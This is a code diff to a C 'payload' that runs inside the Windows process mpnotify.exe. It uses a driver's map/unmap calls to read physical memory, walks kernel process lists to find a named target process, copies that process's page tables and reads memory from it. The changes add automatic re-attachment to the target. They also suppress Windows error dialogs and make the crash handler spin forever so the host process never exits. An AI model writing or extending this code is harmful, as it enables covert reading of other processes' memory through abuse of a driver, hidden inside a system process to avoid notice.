@@ -26,6 +26,7 @@
 #include <intrin.h>
 #include "../../src/common/engine_core.h"
 #include "../../src/common/params.h"
+#include "features_diag.h"
 
 typedef unsigned long long u64;
 typedef unsigned int u32;
@@ -82,6 +83,9 @@ static int g_gui_started;
 static u64 g_mutex;          /* Local\IgniteRobRunPhysicalMap */
 static u32 g_ioctl_pairs;    /* driver map/unmap pairs used */
 static volatile robrun_params* g_prm;  /* live breadcrumb target */
+static int g_target_bound;
+static u32 g_target_watch_ms;
+void feat_target_reset(void);
 
 /* params block living in the dedicated .params section (loader fills it) */
 #pragma section(".params", read, write)
@@ -525,7 +529,7 @@ static int walk_validated(engine_ctx* ctx, engine_ops* ops, u64 cr3, u64 va,
                          &entry, 8, 0) != ENGINE_OK) {
         g_walk_fail = 41; return 0;
     }
-    if ((entry & 1) == 0) { g_walk_fail = 42; return 0; }
+    if ((entry & 1) == 0 && (entry & 0xC00ull) != 0x800ull) { g_walk_fail = 42; return 0; }
     *pa_out = (entry & ROBRUN_PAGE_MASK) + (va & 0xFFF);
     return 1;
 }
@@ -1185,7 +1189,7 @@ static int walk_processes(engine_ctx* ctx, engine_ops* ops,
                           u32 host_pid, u32 tgt_pid, const wchar_t* wname,
                           u64* host_eproc, u64* host_dtb,
                           u64* tgt_eproc, u64* tgt_dtb, u64* tgt_base,
-                          u64* tgt_peb) {
+                          u64* tgt_peb, u32* out_tgt_pid) {
     char want[32];
     u64 want_len = 0;
     for (; wname[want_len] && want_len < 15; want_len++) {
@@ -1195,7 +1199,8 @@ static int walk_processes(engine_ctx* ctx, engine_ops* ops,
     }
     want[want_len] = 0;
 
-    int have_host = 0, have_tgt = 0;
+    int have_host = (host_pid == 0) ? 1 : 0;
+    int have_tgt = (tgt_pid == 0xFFFFFFFFu || want_len == 0) ? 1 : 0;
     u32 steps = 0, read_fail = 0;
     u64 cr3s[4] = { g_sys_cr3, 0, 0, 0 };   /* session-isolation bridge */
     for (int dir = 0; dir < 2 && !(have_host && have_tgt); dir++) {
@@ -1292,6 +1297,7 @@ static int walk_processes(engine_ctx* ctx, engine_ops* ops,
                 if (tgt_dtb) *tgt_dtb = dtb & ROBRUN_PAGE_MASK;
                 if (tgt_base) *tgt_base = base;
                 if (tgt_peb) *tgt_peb = peb;
+                if (out_tgt_pid) *out_tgt_pid = pid;
                 have_tgt = 1;
             }
         }
@@ -1304,17 +1310,106 @@ static int walk_processes(engine_ctx* ctx, engine_ops* ops,
     return (have_host ? 1 : 0) | (have_tgt ? 2 : 0);
 }
 
+static void target_detach(void) {
+    g_target_bound = 0;
+    g_tgt_cr3 = 0;
+    g_marker_va = 0;
+    g_marker_size = 0;
+    g_ctx.pml4_base2 = 0;
+    g_ctx.generation++;
+    mem_set(g_ctx.cached_pml4, 0, sizeof(g_ctx.cached_pml4));
+    engine_cache_init(&g_cache);
+    if (g_prm) {
+        g_prm->target_pid = 0;
+        g_prm->marker_va = 0;
+        g_prm->marker_size = 0;
+        g_prm->reserved3 = 0;
+        g_prm->reserved4 = 0;
+        g_prm->out_target_cr3 = 0;
+        g_prm->out_target_eproc = 0;
+        g_prm->out_target_base = 0;
+        g_prm->out_target_active = 0;
+    }
+    feat_target_reset();
+}
+
+static int target_bind(u32 pid, u64 eproc, u64 dtb, u64 base, u64 peb) {
+    if (!g_prm || !pid || !dtb) return 0;
+    dtb &= ROBRUN_PAGE_MASK;
+    mem_set(g_ctx.cached_pml4, 0, sizeof(g_ctx.cached_pml4));
+    if (engine_phys_copy(&g_ctx, &g_ops, dtb,
+                         g_ctx.cached_pml4, 0x1000, 0) != ENGINE_OK)
+        return 0;
+
+    g_tgt_cr3 = dtb;
+    g_ctx.pml4_base2 = dtb;
+    g_ctx.generation++;
+    engine_cache_init(&g_cache);
+    g_cache.cr3 = dtb;
+    g_cache.generation = g_ctx.generation;
+
+    g_prm->target_pid = pid;
+    g_prm->reserved4 = (u32)peb;
+    g_prm->reserved3 = (u32)(peb >> 32);
+    g_prm->out_target_cr3 = dtb;
+    g_prm->out_target_eproc = eproc;
+    g_prm->out_target_base = base;
+    g_prm->out_target_active = 1;
+    g_prm->out_reattach_count++;
+    g_target_bound = 1;
+    fdiag_set_context(g_prm->out_self_cr3, dtb, pid,
+                      g_ctx.phys_upper, g_ctx.identity_va, g_ctx.identity_size);
+    return 1;
+}
+
+static int target_current_alive(void) {
+    if (!g_target_bound || !g_prm || !g_prm->target_pid || !g_tgt_cr3) return 0;
+
+    /* Fast physical check: a torn-down process zeroes PML4[0x1FF] (kernel entry) */
+    u64 live = 0;
+    if (engine_phys_copy(&g_ctx, &g_ops, (g_tgt_cr3 & ROBRUN_PAGE_MASK) + 0xFF8,
+                         &live, 8, 0) != ENGINE_OK || live == 0)
+        return 0;
+
+    u64 eproc = 0, dtb = 0, base = 0, peb = 0;
+    int found = walk_processes(&g_ctx, &g_ops, 0, g_prm->target_pid,
+                               (const wchar_t*)g_prm->target_name, 0, 0,
+                               &eproc, &dtb, &base, &peb, 0);
+    if ((found & 2) && eproc == g_prm->out_target_eproc &&
+        (dtb & ROBRUN_PAGE_MASK) == g_tgt_cr3 &&
+        base == g_prm->out_target_base) {
+        return 1;
+    }
+    return 0;
+}
+
+void payload_target_watch(u32 now_ms) {
+    if (!g_prm || !g_params) return;
+    if ((u32)(now_ms - g_target_watch_ms) < 1000u) return;
+    g_target_watch_ms = now_ms;
+
+    if (g_target_bound && target_current_alive()) return;
+    if (g_target_bound) target_detach();
+
+    u64 eproc = 0, dtb = 0, base = 0, peb = 0;
+    u32 pid = 0;
+    int found = walk_processes(&g_ctx, &g_ops, 0, 0,
+                               (const wchar_t*)g_prm->target_name, 0, 0,
+                               &eproc, &dtb, &base, &peb, &pid);
+    if (found & 2) target_bind(pid, eproc, dtb, base, peb);
+}
+
 /* vectored crash logger: any severe exception records code / RIP / fault
    type / fault VA / thread / one stack qword into the params block so a
    dead host always explains itself; then lets dispatch continue */
 static long veh_crash_logger(void* eptr) {
-    if (g_prm) {
-        u64 rec = *(volatile u64*)eptr;   /* EXCEPTION_POINTERS.ExceptionRecord */
-        u64 cxr = *(volatile u64*)((u8*)eptr + 8); /* ContextRecord */
-        if (rec) {
-            volatile u8* r = (volatile u8*)rec;
-            u32 code = *(volatile u32*)(r + 0);
-            if (code & 0x80000000u) {
+    u64 rec = *(volatile u64*)eptr;   /* EXCEPTION_POINTERS.ExceptionRecord */
+    u64 cxr = *(volatile u64*)((u8*)eptr + 8); /* ContextRecord */
+    if (rec) {
+        volatile u8* r = (volatile u8*)rec;
+        u32 code = *(volatile u32*)(r + 0);
+        if (code & 0x80000000u) {
+            if (g_prm) {
                 u64 rip = *(volatile u64*)(r + 0x10);
                 u32 inf0 = *(volatile u32*)(r + 0x20);
                 u64 inf1 = *(volatile u64*)(r + 0x28);
@@ -1335,6 +1430,9 @@ static long veh_crash_logger(void* eptr) {
                 g_prm->out_status = 0xEE;
                 g_prm->out_done = 1;
             }
+            /* Never allow mpnotify.exe to terminate or enter Windows Error Reporting!
+               Spin/yield forever on this thread because the process owns a raw PML4 entry. */
+            for (;;) _mm_pause();
         }
     }
     return 0;  /* EXCEPTION_CONTINUE_SEARCH */
@@ -1345,6 +1443,9 @@ static void payload_fail(robrun_params* prm, u32 status) {
     if (prm) {
         prm->out_status = status;
         prm->out_done = 1;
+    }
+    if (status == ROBRUN_STATUS_NO_MUTEX) {
+        return;
     }
     if (!g_gui_started) {
         g_gui_started = 1;
@@ -1494,46 +1595,40 @@ static void payload_body(robrun_params* prm) {
         int nr = get_true_mm_runs(&g_ctx, &g_ops, prm->nt_base, prm->psi_rva,
                                   prm->ram_upper, rb, rs, 32);
         if (g_prm) g_prm->out_dbg[46] = (u8)(nr > 0 ? nr : 0);
+        /* The payload records the run count it actually used: >ENGINE_MAX_RANGES
+           means the identity fast path stops covering all of RAM. */
+        fdiag_set_mm_runs((uint32_t)(nr > 0 ? nr : 0));
         if (nr > 0) {
+            u64 max_pa = 0;
             g_ctx.range_count = 0;
             for (int i = 0; i < nr && i < ENGINE_MAX_RANGES; i++) {
                 g_ctx.ranges[g_ctx.range_count].base = rb[i];
                 g_ctx.ranges[g_ctx.range_count].size = rs[i];
+                if (rb[i] + rs[i] > max_pa)
+                    max_pa = rb[i] + rs[i];
                 g_ctx.range_count++;
+            }
+            if (max_pa > g_ram_upper) {
+                g_ram_upper = max_pa;
+                g_ctx.phys_upper = max_pa;
             }
         }
     }
     prm->out_status = 140;
 
-    /* 5. find the host by pid and the target through ActiveProcessLinks */
+    /* 5. find the host by pid and the target through ActiveProcessLinks.
+       Find self_dtb first and install the 1 GiB identity page map IMMEDIATELY
+       so that validating the target's PEB/ImageBase at physical addresses >8 GiB
+       never needs temporary AsIO2 section mappings. */
     u64 self_dtb = 0, self_eproc = 0;
-    u64 tgt_dtb = 0, tgt_eproc = 0, tgt_base = 0, tgt_peb = 0;
-    int processes = walk_processes(&g_ctx, &g_ops, prm->host_pid,
-                                   prm->target_pid, prm->target_name,
-                                   &self_eproc, &self_dtb,
-                                   &tgt_eproc, &tgt_dtb, &tgt_base, &tgt_peb);
-    if (!(processes & 1) || !self_dtb) {
+    int self_found = walk_processes(&g_ctx, &g_ops, prm->host_pid,
+                                    0xFFFFFFFFu, L"mpnotify.exe",
+                                    &self_eproc, &self_dtb,
+                                    0, 0, 0, 0, 0);
+    if (!(self_found & 1) || !self_dtb) {
         payload_fail(prm, ROBRUN_STATUS_NO_SELF);
         return;
     }
-    if (!(processes & 2) || !tgt_dtb) {
-        payload_fail(prm, ROBRUN_STATUS_NO_TARGET);
-        return;
-    }
-    if (tgt_peb) {
-        prm->reserved4 = (u32)tgt_peb;
-        prm->reserved3 = (u32)(tgt_peb >> 32);
-    }
-    prm->out_status = 150;
-    g_tgt_cr3 = tgt_dtb;
-    /* ARTIC's context-level PML4 cache belongs to the current target. */
-    g_ctx.pml4_base2 = tgt_dtb;
-    if (engine_phys_copy(&g_ctx, &g_ops, tgt_dtb,
-                         g_ctx.cached_pml4, 0x1000, 0) != ENGINE_OK) {
-        payload_fail(prm, ROBRUN_STATUS_READ_FAIL);
-        return;
-    }
-    g_ctx.generation++;
 
     u64 bootstrap_va = g_ctx.identity_va;
     u64 bootstrap_handle = g_ctx.identity_handle;
@@ -1546,15 +1641,7 @@ static void payload_body(robrun_params* prm) {
         return;
     }
     prm->out_identity_va = g_ctx.identity_va;
-
-    g_marker_va = prm->marker_va;
-    g_marker_size = prm->marker_size;
-    g_write_tick = prm->write_tick;
-    g_params = prm;
     prm->out_self_cr3 = self_dtb;
-    prm->out_target_cr3 = tgt_dtb;
-    prm->out_target_eproc = tgt_eproc;
-    prm->out_target_base = tgt_base;
 
     /* 6. identity window already live — verify it against a temp map */
     prm->out_status = 160;
@@ -1564,9 +1651,9 @@ static void payload_body(robrun_params* prm) {
         u64 t0 = 0, w0 = 0;
         u64 saved = g_ctx.identity_va;
         g_ctx.identity_va = 0;
-        engine_phys_copy(&g_ctx, &g_ops, tgt_dtb + 0xFF8, &t0, 8, 0);
+        engine_phys_copy(&g_ctx, &g_ops, self_dtb + 0xFF8, &t0, 8, 0);
         g_ctx.identity_va = saved;
-        engine_phys_copy(&g_ctx, &g_ops, tgt_dtb + 0xFF8, &w0, 8, 0);
+        engine_phys_copy(&g_ctx, &g_ops, self_dtb + 0xFF8, &w0, 8, 0);
         mem_copy((u8*)prm->out_written, &t0, 8);
         mem_copy((u8*)prm->out_written + 8, &w0, 8);
         if (t0 == 0 || w0 != t0) {
@@ -1582,6 +1669,42 @@ static void payload_body(robrun_params* prm) {
     p_NtClose(g_device);
     g_device = 0;
     g_ctx.device = (u64)-1;
+    g_params = prm;
+
+    u64 tgt_dtb = 0, tgt_eproc = 0, tgt_base = 0, tgt_peb = 0;
+    u32 found_tgt_pid = 0;
+    int processes = walk_processes(&g_ctx, &g_ops, 0,
+                                   prm->target_pid, prm->target_name,
+                                   0, 0,
+                                   &tgt_eproc, &tgt_dtb, &tgt_base, &tgt_peb,
+                                   &found_tgt_pid);
+    if (!(processes & 2) || !tgt_dtb) {
+        payload_fail(prm, ROBRUN_STATUS_NO_TARGET);
+        return;
+    }
+    if (!prm->target_pid && found_tgt_pid)
+        prm->target_pid = found_tgt_pid;
+    if (tgt_peb) {
+        prm->reserved4 = (u32)tgt_peb;
+        prm->reserved3 = (u32)(tgt_peb >> 32);
+    }
+    prm->out_status = 150;
+    g_tgt_cr3 = tgt_dtb;
+    /* ARTIC's context-level PML4 cache belongs to the current target. */
+    g_ctx.pml4_base2 = tgt_dtb;
+    if (engine_phys_copy(&g_ctx, &g_ops, tgt_dtb,
+                         g_ctx.cached_pml4, 0x1000, 0) != ENGINE_OK) {
+        payload_fail(prm, ROBRUN_STATUS_READ_FAIL);
+        return;
+    }
+    g_ctx.generation++;
+
+    g_marker_va = prm->marker_va;
+    g_marker_size = prm->marker_size;
+    g_write_tick = prm->write_tick;
+    prm->out_target_cr3 = tgt_dtb;
+    prm->out_target_eproc = tgt_eproc;
+    prm->out_target_base = tgt_base;
 
     /* 7. read the planted pattern from the target */
     engine_cache_init(&g_cache);
@@ -1667,6 +1790,8 @@ static void payload_body(robrun_params* prm) {
     }
 
     prm->out_ioctl_pairs = g_ioctl_pairs;
+    g_target_bound = 1;
+    prm->out_target_active = 1;
     prm->out_status = ROBRUN_STATUS_OK;
     prm->out_done = 1;
     if (!g_gui_started) {
@@ -1697,11 +1822,16 @@ void PayloadEntry(void* unused) {
     payload_body(prm);
 }
 
+__declspec(dllimport) unsigned int __stdcall SetErrorMode(unsigned int mode);
 extern __declspec(dllimport) void __stdcall Sleep(unsigned long milliseconds);
 
 #undef main
 int main(int argc, char** argv, char** envp) {
     (void)argc; (void)argv; (void)envp;
+    /* SEM_FAILCRITICALERRORS (0x01) | SEM_NOGPFAULTERRORBOX (0x02) | SEM_NOOPENFILEERRORBOX (0x8000):
+       suppress the Windows "Windows NT Multiple Provider Notification Application has stopped working"
+       WER dialog inside mpnotify.exe */
+    SetErrorMode(0x8003u);
     PayloadEntry((void*)0);
     for (;;) Sleep(0xFFFFFFFFu);
 }
